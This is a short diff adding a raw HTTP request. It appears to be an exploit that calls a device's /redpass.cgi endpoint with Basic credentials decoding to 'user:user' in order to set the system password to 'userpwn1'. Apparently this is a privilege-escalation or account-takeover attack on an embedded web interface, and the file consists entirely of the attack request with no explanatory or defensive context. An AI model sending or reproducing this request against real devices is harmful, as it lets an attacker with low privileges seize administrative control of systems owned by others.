@@ -1,0 +1,5 @@
+GET /redpass.cgi?sysPassword=userpwn1 HTTP/1.1
+Host: <host>
+Authorization: Basic dXNlcjp1c2Vy
+Connection: close
+
